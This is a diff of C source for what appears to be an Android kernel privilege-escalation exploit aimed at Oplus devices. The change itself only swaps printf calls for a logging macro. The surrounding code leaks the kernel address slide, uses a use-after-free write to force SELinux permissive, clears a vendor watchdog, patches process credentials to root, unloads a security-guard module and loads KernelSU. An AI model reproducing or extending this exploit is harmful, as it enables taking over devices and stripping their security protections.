@@ -141,12 +141,12 @@ static int resolve_ksud(char *out, size_t cap) {    const char *env = getenv("PY
 
         snprintf(cmd, sizeof(cmd), "pm path '%s' 2>/dev/null", manager_pkg());
         if (shell_capture(cmd, res, sizeof(res)) != 0) {
-            printf("[k] pm path failed\n");
+            UHIDROOT_LOG("[k] pm path failed\n");
             return -1;
         }
         p = strstr(res, "package:");
         if (!p) {
-            printf("[k] pm path empty [%.120s]\n", res);
+            UHIDROOT_LOG("[k] pm path empty [%.120s]\n", res);
             return -1;
         }
         p += 8;
@@ -155,7 +155,7 @@ static int resolve_ksud(char *out, size_t cap) {    const char *env = getenv("PY
             *nl = 0;
         sfx = strstr(p, "/base.apk");
         if (!sfx) {
-            printf("[k] apk path unexpected [%.200s]\n", p);
+            UHIDROOT_LOG("[k] apk path unexpected [%.200s]\n", p);
             return -1;
         }
         {
@@ -174,7 +174,7 @@ static int resolve_ksud(char *out, size_t cap) {    const char *env = getenv("PY
                          "ls '%s/lib/arm64' 2>&1 | tr '\\n' ' ' | head -c 500", dir);
                 ls[0] = 0;
                 (void)shell_capture(c2, ls, sizeof(ls));
-                printf("[k] apk dir lib/arm64: %.500s\n", ls);
+                UHIDROOT_LOG("[k] apk dir lib/arm64: %.500s\n", ls);
             }
             for (unsigned i = 0; i < sizeof(libs) / sizeof(libs[0]); i++) {
                 struct stat st;
@@ -213,7 +213,7 @@ static int resolve_ksud(char *out, size_t cap) {    const char *env = getenv("PY
                                        : lib_has_ksud_str(cand))) {
                             snprintf(out, cap, "%s", cand);
                             snprintf(g_ksud, sizeof(g_ksud), "%s", cand);
-                            printf("[k] ksud probed: %s\n", t);
+                            UHIDROOT_LOG("[k] ksud probed: %s\n", t);
                             return 0;
                         }
                     }
@@ -239,12 +239,12 @@ static int resolve_ksud(char *out, size_t cap) {    const char *env = getenv("PY
                         st.st_size > 100000) {
                         snprintf(out, cap, "%s", "/data/local/tmp/.ksud_tmp");
                         snprintf(g_ksud, sizeof(g_ksud), "%s", out);
-                        printf("[k] ksud staged from apk (%s)\n", zents[i]);
+                        UHIDROOT_LOG("[k] ksud staged from apk (%s)\n", zents[i]);
                         return 0;
                     }
                 }
             }
-            printf("[k] no candidate ksud under %s\n", dir);
+            UHIDROOT_LOG("[k] no candidate ksud under %s\n", dir);
         }
     }
     return -1;
@@ -315,7 +315,7 @@ static int ensure_assets(void) {
     if (!kmi || !*kmi)
         kmi = "android16-6.12";
     if (resolve_ksud(ksud, sizeof(ksud)) != 0) {
-        printf("[-] ksud not found for %s\n", manager_pkg());
+        UHIDROOT_LOG("[-] ksud not found for %s\n", manager_pkg());
         return -1;
     }
     /* A KO left over from an earlier run may belong to a different manager;
@@ -326,7 +326,7 @@ static int ensure_assets(void) {
              ksud, kmi, WACOM_KO);
     if (shell_capture(cmd, sink, sizeof(sink)) != 0) { /* ignore rc */ }
     if (patch_ko_path() < 0) {
-        printf("[-] KO extract failed (%s %s)\n", manager_pkg(), kmi);
+        UHIDROOT_LOG("[-] KO extract failed (%s %s)\n", manager_pkg(), kmi);
         return -1;
     }
     return 0;
@@ -459,7 +459,7 @@ static int trace_prepare(void) {
         usleep(60000);
         hit = text_has_kmem();
         if (verbose)
-            printf("[t] arm try %d text_hit=%d\n", tries, hit);
+            UHIDROOT_LOG("[t] arm try %d text_hit=%d\n", tries, hit);
         trace_wr(TR_PATH "/tracing_on", "0");
         trace_reset();
         if (hit) {
@@ -543,7 +543,7 @@ static void scan_ring(const unsigned char *b, size_t n, int pid,
                 (unsigned long long)(u64le(p + 8) & 0x1fffffUL) == CRED_SITE_LOW21 &&
                 u32le(p + 4) != (unsigned)pid) {
                 unsigned d2 = u32le(p + 24);
-                printf("[Y] pid=%u req=%#llx name=%.*s\n", epid,
+                UHIDROOT_LOG("[Y] pid=%u req=%#llx name=%.*s\n", epid,
                        (unsigned long long)u64le(p + 32),
                        (int)(d2 >> 16), (const char *)(p + (d2 & 0xffff)));
             }
@@ -582,13 +582,13 @@ static void scan_ring(const unsigned char *b, size_t n, int pid,
                     if (noff + nlen <= elen && nlen == 9 &&
                         !memcmp(p + noff, "avc_node", 8) && r->navc < 4) {
                         r->avc[r->navc++] = ptr;
-                        printf("[a] avc_node pid=%d ptr=%#llx req=%#llx\n",
+                        UHIDROOT_LOG("[a] avc_node pid=%d ptr=%#llx req=%#llx\n",
                                epid, (unsigned long long)ptr,
                                (unsigned long long)req);
                     }
                     if (verbose && r->dup < 10) {
                         r->dup++;
-                        printf("[c] site=%#llx ptr=%#llx req=%#llx name=%.*s\n",
+                        UHIDROOT_LOG("[c] site=%#llx ptr=%#llx req=%#llx name=%.*s\n",
                                (unsigned long long)site,
                                (unsigned long long)ptr,
                                (unsigned long long)req,
@@ -623,7 +623,7 @@ static void scan_ring(const unsigned char *b, size_t n, int pid,
 
                     if (verbose && r->dup < 10) {
                         r->dup++;
-                        printf("[k] type=%#x site=%#llx ptr=%#llx req=%#llx\n",
+                        UHIDROOT_LOG("[k] type=%#x site=%#llx ptr=%#llx req=%#llx\n",
                                etype, (unsigned long long)site,
                                (unsigned long long)ptr,
                                (unsigned long long)req);
@@ -642,7 +642,7 @@ static void scan_ring(const unsigned char *b, size_t n, int pid,
                             r->pair_blob[r->npairs] = 0;
                             r->npairs++;
                         }
-                        printf("[C] cred pid=%d site=%#llx ptr=%#llx req=%#llx type=%#x\n",
+                        UHIDROOT_LOG("[C] cred pid=%d site=%#llx ptr=%#llx req=%#llx type=%#x\n",
                                epid, (unsigned long long)site,
                                (unsigned long long)ptr,
                                (unsigned long long)req, etype);
@@ -651,7 +651,7 @@ static void scan_ring(const unsigned char *b, size_t n, int pid,
                     if (req >= BLOB_REQ_MIN && req <= BLOB_REQ_MAX &&
                         (low == BLOB_SITE_A || low == BLOB_SITE_B)) {
                         if (verbose)
-                            printf("[k] blob site=%#llx ptr=%#llx req=%#llx type=%#x\n",
+                            UHIDROOT_LOG("[k] blob site=%#llx ptr=%#llx req=%#llx type=%#x\n",
                                    (unsigned long long)site,
                                    (unsigned long long)ptr,
                                    (unsigned long long)req, etype);
@@ -857,7 +857,7 @@ static void repair_screenshot(void) {
         usleep(500000);
     }
     if (tries >= 20) {
-        printf("[a] screenshot repair: package service unavailable\n");
+        UHIDROOT_LOG("[a] screenshot repair: package service unavailable\n");
         return;
     }
     {
@@ -875,7 +875,7 @@ static void repair_screenshot(void) {
             snprintf(sfx, sizeof(ksud) - (size_t)(sfx - ksud),
                      "/lib/arm64/libksud.so");
         else {
-            printf("[a] screenshot repair: unexpected apk path\n");
+            UHIDROOT_LOG("[a] screenshot repair: unexpected apk path\n");
             return;
         }
     }
@@ -900,7 +900,7 @@ static void repair_screenshot(void) {
         }
         usleep(500000);
     }
-    printf("[a] screenshot_service=%d\n",
+    UHIDROOT_LOG("[a] screenshot_service=%d\n",
            file_contains("/data/local/tmp/.shotok", "1"));
 }
 
@@ -1021,27 +1021,27 @@ static int stage_permissive(void) {
             usleep(300000);
     }
     if (!ok_lo || !ok_hi) {
-        printf("[s] slide leak failed lo=%d hi=%d\n", ok_lo, ok_hi);
+        UHIDROOT_LOG("[s] slide leak failed lo=%d hi=%d\n", ok_lo, ok_hi);
         return -1;
     }
     func = ((unsigned long long)hi << 32) | lo;
     slide = func - LINK_ADD_WORKER;
     if ((slide & 0x1fffffULL) != 0) {
-        printf("[s] slide misaligned func=%#llx slide=%#llx\n", func, slide);
+        UHIDROOT_LOG("[s] slide misaligned func=%#llx slide=%#llx\n", func, slide);
         return -1;
     }
     st = LINK_SELINUX_STATE + slide;
     g_stage_slide = slide;
-    printf("[s] slide=%#llx st=%#llx\n", slide, st);
+    UHIDROOT_LOG("[s] slide=%#llx st=%#llx\n", slide, st);
     /* vendor watchdog sits on __tracepoint_sys_exit; clear its callbacks
        before any process of ours gains root, or it is reaped on exit. */
     {
         int vrc = uaf_write_once(LINK_SYS_EXIT_FUNCS + slide, 96, 1);
 
-        printf("[v] vr_clear=%d\n", vrc);
+        UHIDROOT_LOG("[v] vr_clear=%d\n", vrc);
     }
     if (try_permissive(st) < 0) {
-        printf("[s] permissive failed\n");
+        UHIDROOT_LOG("[s] permissive failed\n");
         return -1;
     }
     for (int i = 0; i < 6; i++) {
@@ -1051,7 +1051,7 @@ static int stage_permissive(void) {
         uaf_write_once(st + 1, 1024, 0);
     }
     file_first_char("/sys/fs/selinux/mls", &v);
-    printf("[s] permissive=%ldms mls=%c\n", now_ms() - t0, v ? v : '?');
+    UHIDROOT_LOG("[s] permissive=%ldms mls=%c\n", now_ms() - t0, v ? v : '?');
     return v == '1' ? 0 : -1;
 }
 
@@ -1124,7 +1124,7 @@ static void dump_agent_res(void)
         if (!strncmp(line, "GS", 2) || !strncmp(line, "GATE", 4) ||
             !strncmp(line, "GT", 2) || !strncmp(line, "MISS", 4) ||
             !strncmp(line, "LOADKSU", 7))
-            printf("[a] %s\n", line);
+            UHIDROOT_LOG("[a] %s\n", line);
     }
 }
 
@@ -1143,15 +1143,15 @@ static void dump_tail(const char *tag)
     ssize_t n;
     off_t end;
 
-    if (fd < 0) { printf("[a] %s: res unavailable\n", tag); return; }
+    if (fd < 0) { UHIDROOT_LOG("[a] %s: res unavailable\n", tag); return; }
     end = lseek(fd, 0, SEEK_END);
     if (end > 7000) lseek(fd, end - 7000, SEEK_SET);
     else lseek(fd, 0, SEEK_SET);
     n = read(fd, b, sizeof(b) - 1);
     close(fd);
-    if (n <= 0) { printf("[a] %s: empty\n", tag); return; }
+    if (n <= 0) { UHIDROOT_LOG("[a] %s: empty\n", tag); return; }
     b[n] = 0;
-    printf("[a] %s tail:\n%s\n", tag, b);
+    UHIDROOT_LOG("[a] %s tail:\n%s\n", tag, b);
 }
 
 static void dump_file_all(const char *path, const char *tag)
@@ -1161,15 +1161,15 @@ static void dump_file_all(const char *path, const char *tag)
     ssize_t n;
     off_t end;
 
-    if (fd < 0) { printf("[a] %s: unavailable\n", tag); return; }
+    if (fd < 0) { UHIDROOT_LOG("[a] %s: unavailable\n", tag); return; }
     end = lseek(fd, 0, SEEK_END);
     if (end > 3800) lseek(fd, end - 3800, SEEK_SET);
     else lseek(fd, 0, SEEK_SET);
     n = read(fd, b, sizeof(b) - 1);
     close(fd);
-    if (n <= 0) { printf("[a] %s: empty\n", tag); return; }
+    if (n <= 0) { UHIDROOT_LOG("[a] %s: empty\n", tag); return; }
     b[n] = 0;
-    printf("[a] %s:\n%s\n", tag, b);
+    UHIDROOT_LOG("[a] %s:\n%s\n", tag, b);
 }
 
 static char agent_state(void)
@@ -1201,15 +1201,15 @@ static __attribute__((used, noinline)) int run_ksu_stage(void)
     char cmd[128];
 
     if (!g_stage_slide) {
-        printf("[-] no slide\n");
+        UHIDROOT_LOG("[-] no slide\n");
         return -1;
     }
-    printf("[k] agent_alive=%d state=%c\n",
+    UHIDROOT_LOG("[k] agent_alive=%d state=%c\n",
            g_child_pid > 0 && kill(g_child_pid, 0) == 0, agent_state());
     {
         int wst = 0;
         pid_t wr = waitpid(g_child_pid, &wst, WNOHANG);
-        printf("[k] agent_wait=%d st=%#x sig=%d\n", (int)wr, wst,
+        UHIDROOT_LOG("[k] agent_wait=%d st=%#x sig=%d\n", (int)wr, wst,
                WIFSIGNALED(wst) ? WTERMSIG(wst) : 0);
     }
     dump_file_all(agent_exit_path(), "agent.exit");
@@ -1224,15 +1224,15 @@ static __attribute__((used, noinline)) int run_ksu_stage(void)
         if (nt == 0)
             usleep(100000);
     }
-    printf("[k] gate targets=%d\n", nt);
+    UHIDROOT_LOG("[k] gate targets=%d\n", nt);
     dump_agent_res();
     dump_tail("gatescan");
     for (int i = 0; i < nt; i++) {
         if (uaf_write_once(targets[i], 160, 1) == 0)
             zeroed++;
-        printf("[k] zero[%d]=%#llx fired\n", i, targets[i]);
+        UHIDROOT_LOG("[k] zero[%d]=%#llx fired\n", i, targets[i]);
     }
-    printf("[k] zeroed=%d/%d\n", zeroed, nt);
+    UHIDROOT_LOG("[k] zeroed=%d/%d\n", zeroed, nt);
     if (nt > 0) {
         char pcmd[320];
         int off = snprintf(pcmd, sizeof(pcmd), "peek");
@@ -1248,7 +1248,7 @@ static __attribute__((used, noinline)) int run_ksu_stage(void)
     if (nt == 0)
         return -1;
     if (ensure_assets() != 0) {
-        printf("[-] assets failed\n");
+        UHIDROOT_LOG("[-] assets failed\n");
         return -1;
     }
     snprintf(cmd, sizeof(cmd), "loadksu %#llx allow_shell=1\n", g_stage_slide);
@@ -1260,7 +1260,7 @@ static __attribute__((used, noinline)) int run_ksu_stage(void)
     }
     demo:
     dump_tail("loadksu");
-    printf("[k] module_live=%d\n", modules_live("kernelsu"));
+    UHIDROOT_LOG("[k] module_live=%d\n", modules_live("kernelsu"));
     if (modules_live("kernelsu") && g_ksud[0]) {
         char script[2048];
 
@@ -1277,7 +1277,7 @@ static __attribute__((used, noinline)) int run_ksu_stage(void)
                  "%s sepolicy patch 'permissive vendor_shsusrd'\\n\" | '%s' debug su",
                  g_ksud, g_ksud, g_ksud, g_ksud, g_ksud, g_ksud, g_ksud);
         run_tool("/system/bin/sh", "-c", script);
-        printf("[k] hal sepolicy done\n");
+        UHIDROOT_LOG("[k] hal sepolicy done\n");
     }
     return modules_live("kernelsu") ? 0 : -1;
 }
@@ -1300,9 +1300,9 @@ static int chain_fast(int pid, unsigned long long cred) {
         return -1;
     slide = (((unsigned long long)hi << 32) | lo) - LINK_ADD_WORKER;
     st = LINK_SELINUX_STATE + slide;
-    printf("[f] slide=%#llx st=%#llx\n", slide, st);
+    UHIDROOT_LOG("[f] slide=%#llx st=%#llx\n", slide, st);
     if (try_permissive(st) < 0) {
-        printf("[f] permissive failed\n");
+        UHIDROOT_LOG("[f] permissive failed\n");
         return -1;
     }
     {
@@ -1315,7 +1315,7 @@ static int chain_fast(int pid, unsigned long long cred) {
             uaf_write_once(st + 1, 1024, 0);
         }
         file_first_char("/sys/fs/selinux/mls", &v);
-        printf("[f] permissive=%ldms mls=%c\n", now_ms() - t0, v ? v : '?');
+        UHIDROOT_LOG("[f] permissive=%ldms mls=%c\n", now_ms() - t0, v ? v : '?');
     }
     run_tool("/system/bin/sh", "-c",
              "am force-stop com.oplus.securitypermission; "
@@ -1329,7 +1329,7 @@ static int chain_fast(int pid, unsigned long long cred) {
     }
     for (int i = 0; i < 40 && modules_have("oplus_secure_guard_new"); i++)
         usleep(50000);
-    printf("[f] guard_left2=%d %ldms\n",
+    UHIDROOT_LOG("[f] guard_left2=%d %ldms\n",
            modules_have("oplus_secure_guard_new"), now_ms() - t0);
     fd = open("/data/local/tmp/agent.cmd", O_WRONLY | O_TRUNC);
     if (fd >= 0) {
@@ -1343,7 +1343,7 @@ static int chain_fast(int pid, unsigned long long cred) {
             break;
         usleep(100000);
     }
-    printf("[f] reloadpolicy=%d %ldms\n",
+    UHIDROOT_LOG("[f] reloadpolicy=%d %ldms\n",
            file_contains("/data/local/tmp/agent.res", "RELOADPOLICY wr=2315154"),
            now_ms() - t0);
     fd = open("/data/local/tmp/agent.cmd", O_WRONLY | O_TRUNC);
@@ -1365,7 +1365,7 @@ static int chain_fast(int pid, unsigned long long cred) {
         char v = 0;
 
         file_first_char("/sys/fs/selinux/enforce", &v);
-        printf("[f] module_live=%d enforce=%c total=%ldms\n",
+        UHIDROOT_LOG("[f] module_live=%d enforce=%c total=%ldms\n",
                modules_live("kernelsu"), v ? v : '?', now_ms() - t0);
     }
     if (modules_live("kernelsu")) {
@@ -1415,7 +1415,7 @@ static int chain_fast(int pid, unsigned long long cred) {
                  "printf 'sh /data/local/tmp/post.sh\\n' | '%s' debug su 2>&1 | tail -8",
                  ksud);
         run_tool("/system/bin/sh", "-c", script);
-        printf("[f] root_post done %ldms guard_left=%d\n",
+        UHIDROOT_LOG("[f] root_post done %ldms guard_left=%d\n",
                now_ms() - t0, modules_have("oplus_secure_guard_new"));
     }
     return modules_live("kernelsu") ? 0 : -1;
@@ -1459,9 +1459,9 @@ static int chain_all(int pid, unsigned long long cred) {
 
                     if (nl)
                         *nl = 0;
-                    printf("[a] %s\n", p2);
+                    UHIDROOT_LOG("[a] %s\n", p2);
                 } else {
-                    printf("[a] unloadguard: no marker\n");
+                    UHIDROOT_LOG("[a] unloadguard: no marker\n");
                 }
             }
         }
@@ -1473,17 +1473,17 @@ static int chain_all(int pid, unsigned long long cred) {
         return -1;
     slide = (((unsigned long long)hi << 32) | lo) - LINK_ADD_WORKER;
     st = LINK_SELINUX_STATE + slide;
-    printf("[a] slide=%#llx selinux_state=%#llx\n", slide, st);
+    UHIDROOT_LOG("[a] slide=%#llx selinux_state=%#llx\n", slide, st);
     if (try_permissive(st) < 0) {
-        printf("[a] permissive failed\n");
+        UHIDROOT_LOG("[a] permissive failed\n");
         return -1;
     }
-    printf("[a] permissive ok %ldms\n", now_ms() - t0);
+    UHIDROOT_LOG("[a] permissive ok %ldms\n", now_ms() - t0);
     if (try_initialized(st) < 0) {
-        printf("[a] initialized failed\n");
+        UHIDROOT_LOG("[a] initialized failed\n");
         return -1;
     }
-    printf("[a] initialized ok %ldms\n", now_ms() - t0);
+    UHIDROOT_LOG("[a] initialized ok %ldms\n", now_ms() - t0);
     if (exec_test)
         patch_full_caps(pid, cred);
     fd = open("/data/local/tmp/agent.cmd", O_WRONLY | O_TRUNC);
@@ -1508,7 +1508,7 @@ static int chain_all(int pid, unsigned long long cred) {
             }
             usleep(100000);
         }
-        printf("[a] stoprisk=%d %ldms\n", ok, now_ms() - t0);
+        UHIDROOT_LOG("[a] stoprisk=%d %ldms\n", ok, now_ms() - t0);
     }
     if (exec_test) {
         fd = open("/data/local/tmp/agent.cmd", O_WRONLY | O_TRUNC);
@@ -1540,7 +1540,7 @@ static int chain_all(int pid, unsigned long long cred) {
 
                     if (nl)
                         *nl = 0;
-                    printf("[x] %s\n", p2);
+                    UHIDROOT_LOG("[x] %s\n", p2);
                 }
             }
         }
@@ -1557,7 +1557,7 @@ static int chain_all(int pid, unsigned long long cred) {
             break;
         usleep(100000);
     }
-    printf("[a] reloadpolicy=%d %ldms\n",
+    UHIDROOT_LOG("[a] reloadpolicy=%d %ldms\n",
            file_contains("/data/local/tmp/agent.res", "RELOADPOLICY wr="),
            now_ms() - t0);
     {
@@ -1578,7 +1578,7 @@ static int chain_all(int pid, unsigned long long cred) {
                 break;
             usleep(100000);
         }
-        printf("[f] dumppolicy=%d %ldms\n",
+        UHIDROOT_LOG("[f] dumppolicy=%d %ldms\n",
                file_contains("/data/local/tmp/agent.res", "DUMPPOLICY wr="),
                now_ms() - t0);
     }
@@ -1594,7 +1594,7 @@ static int chain_all(int pid, unsigned long long cred) {
             break;
         usleep(100000);
     }
-    printf("[f] reloadpolicy=%d %ldms\n",
+    UHIDROOT_LOG("[f] reloadpolicy=%d %ldms\n",
            file_contains("/data/local/tmp/agent.res", "RELOADPOLICY wr=2315154"),
            now_ms() - t0);
     fd = open("/data/local/tmp/agent.cmd", O_WRONLY | O_TRUNC);
@@ -1619,7 +1619,7 @@ static int chain_all(int pid, unsigned long long cred) {
         char v = 0;
 
         file_first_char("/sys/fs/selinux/enforce", &v);
-        printf("[a] module_live=%d enforce=%c total=%ldms\n",
+        UHIDROOT_LOG("[a] module_live=%d enforce=%c total=%ldms\n",
                modules_live("kernelsu"), v ? v : '?', now_ms() - t0);
     }
     return modules_live("kernelsu") ? 0 : -1;
@@ -1706,7 +1706,7 @@ static void patch_full_caps(int pid, unsigned long long cred) {
                          sscanf(line + 7, "%llx", &v) == 1)
                     la = v == 0x0e00050000ULL;
             }
-            printf("[p] caps r%d inh=%d prm=%d bnd=%d amb=%d\n",
+            UHIDROOT_LOG("[p] caps r%d inh=%d prm=%d bnd=%d amb=%d\n",
                    r, li, lp, lb, la);
         }
 }
@@ -1726,7 +1726,7 @@ static void patch_agent(int pid, unsigned long long cred, int want_root,
         unsigned long long cap = 0;
 
         if (kill(pid, 0) != 0) {
-            printf("[p] agent %d is gone, abort\n", pid);
+            UHIDROOT_LOG("[p] agent %d is gone, abort\n", pid);
             return;
         }
         if (want_root && !lu)
@@ -1746,14 +1746,14 @@ static void patch_agent(int pid, unsigned long long cred, int want_root,
             lf = fsuid == 0;
             lc = cap == 0x0e00050000ULL;
         }
-        printf("[p] round %d %ldms uid=%d euid=%d fsuid=%d cap=%#llx\n",
+        UHIDROOT_LOG("[p] round %d %ldms uid=%d euid=%d fsuid=%d cap=%#llx\n",
                r, now_ms() - t0, lu, euid, fsuid, cap);
         done = (!want_root || (lu && le)) && (!want_caps || (lf && lc));
         if (done)
             break;
         spray = 4096;
     }
-    printf("[p] patch total %ldms uid=%d euid=%d fsuid=%d cap=%d\n",
+    UHIDROOT_LOG("[p] patch total %ldms uid=%d euid=%d fsuid=%d cap=%d\n",
            now_ms() - t_all, lu, le, lf, lc);
 }
 
@@ -1907,22 +1907,22 @@ int main(int argc, char **argv) {
         pr_early = stage_permissive();
 
     if (trace_prepare() < 0) {
-        printf("[-] trace prepare failed (rss_stat trigger)\n");
+        UHIDROOT_LOG("[-] trace prepare failed (rss_stat trigger)\n");
         return 2;
     }
-    printf("[+] kmem events armed\n");
+    UHIDROOT_LOG("[+] kmem events armed\n");
 
     if (watch_pid) {
         child = watch_pid;
         pfd[0] = pfd[1] = -1;
     } else {
         if (pipe(pfd) != 0) {
-            perror("pipe");
+            UHIDROOT_PERROR("pipe");
             return 3;
         }
         child = spawn_gated_child(pfd[0]);
         if (child < 0) {
-            perror("fork");
+            UHIDROOT_PERROR("fork");
             return 3;
         }
         close(pfd[0]);
@@ -1948,14 +1948,14 @@ int main(int argc, char **argv) {
         if (watch_cmd) {
             int fd = open(agent_cmd_path(), O_WRONLY | O_TRUNC);
 
-            printf("[*] cmd open=%d", fd);
+            UHIDROOT_LOG("[*] cmd open=%d", fd);
             if (fd >= 0) {
                 ssize_t wn = write(fd, watch_cmd, strlen(watch_cmd));
 
-                printf(" write=%zd errno=%d", wn, errno);
+                UHIDROOT_LOG(" write=%zd errno=%d", wn, errno);
                 close(fd);
             }
-            printf("\n");
+            UHIDROOT_LOG("\n");
         }
         usleep(1200000);
         if (watch_cmd) {
@@ -1965,7 +1965,7 @@ int main(int argc, char **argv) {
 
             if (fd >= 0)
                 close(fd);
-            printf("[*] cmd after: n=%zd\n", n);
+            UHIDROOT_LOG("[*] cmd after: n=%zd\n", n);
         }
     } else {
         if (write(pfd[1], "x", 1) != 1)
@@ -1977,30 +1977,30 @@ int main(int argc, char **argv) {
     waitpid(rd, NULL, 0);
     res = sh->res;
     waitpid(child, NULL, WNOHANG);
-    printf("[*] child=%d captured pid_hits=%d\n", (int)child, res.pid_hits);
+    UHIDROOT_LOG("[*] child=%d captured pid_hits=%d\n", (int)child, res.pid_hits);
 
-    printf("[*] cache_any=%d cred_any=%d\n", res.cache_any, res.cred_any);
-    printf("[*] reads=%lu unaligned=%lu rmin=%lu rmax=%lu\n",
+    UHIDROOT_LOG("[*] cache_any=%d cred_any=%d\n", res.cache_any, res.cred_any);
+    UHIDROOT_LOG("[*] reads=%lu unaligned=%lu rmin=%lu rmax=%lu\n",
            sh->reads, sh->unaligned, sh->rmin, sh->rmax);
-    printf("[*] pid_hits=%d cred_hits=%d blob_hits=%d pairs=%d creds=%d\n",
+    UHIDROOT_LOG("[*] pid_hits=%d cred_hits=%d blob_hits=%d pairs=%d creds=%d\n",
            res.pid_hits, res.cred_hits, res.blob_hits, res.npairs, res.ncreds);
     for (int i = 0; i < res.nhist; i++)
-        printf("[*] type %#x x%d\n", res.hist[i].type, res.hist[i].n);
+        UHIDROOT_LOG("[*] type %#x x%d\n", res.hist[i].type, res.hist[i].n);
     for (int i = 0; i < res.ncreds; i++)
-        printf("[+] cred[%d]=%#llx\n", i,
+        UHIDROOT_LOG("[+] cred[%d]=%#llx\n", i,
                (unsigned long long)res.creds[i]);
     for (int i = 0; i < res.npairs; i++)
-        printf("[+] pair[%d] cred=%#llx blob=%#llx\n", i,
+        UHIDROOT_LOG("[+] pair[%d] cred=%#llx blob=%#llx\n", i,
                (unsigned long long)res.pair_cred[i],
                (unsigned long long)res.pair_blob[i]);
     for (int i = 0; i < res.navc; i++)
-        printf("[+] avc[%d]=%#llx\n", i, res.avc[i]);
+        UHIDROOT_LOG("[+] avc[%d]=%#llx\n", i, res.avc[i]);
     trace_cleanup();
     if (fast_mode && res.npairs > 0) {
         int r = chain_fast((int)child, res.pair_cred[0]);
 
         chain_rc = r;
-        printf("[f] fast rc=%d\n", r);
+        UHIDROOT_LOG("[f] fast rc=%d\n", r);
     } else if (all_mode && res.npairs > 0) {
         int r = chain_all((int)child, res.pair_cred[0]);
 
@@ -2009,7 +2009,7 @@ int main(int argc, char **argv) {
         run_tool("/system/bin/pm", "unstop", "--user 0 com.oplus.exsystemservice");
         if (modules_live("kernelsu"))
             repair_screenshot();
-        printf("[a] chain rc=%d screenshot_ok=%d\n", r,
+        UHIDROOT_LOG("[a] chain rc=%d screenshot_ok=%d\n", r,
                file_contains("/data/local/tmp/.shotok", "1"));
         run_tool("/system/bin/pm", "unstop", "--user 0 com.oplus.exsystemservice");
     } else if (patch_mode && res.npairs > 0) {
@@ -2048,11 +2048,11 @@ int main(int argc, char **argv) {
     if (watch_pid)
         return res.navc > 0 ? 0 : 7;
     if (res.npairs > 0) {
-        printf("[+] HELPER=%d CRED=%#llx\n", (int)child,
+        UHIDROOT_LOG("[+] HELPER=%d CRED=%#llx\n", (int)child,
                (unsigned long long)res.pair_cred[0]);
-        printf("[+] CRED DISCOVERY OK\n");
+        UHIDROOT_LOG("[+] CRED DISCOVERY OK\n");
         return 0;
     }
-    printf("[-] no cred/blob pair found\n");
+    UHIDROOT_LOG("[-] no cred/blob pair found\n");
     return 5;
 }
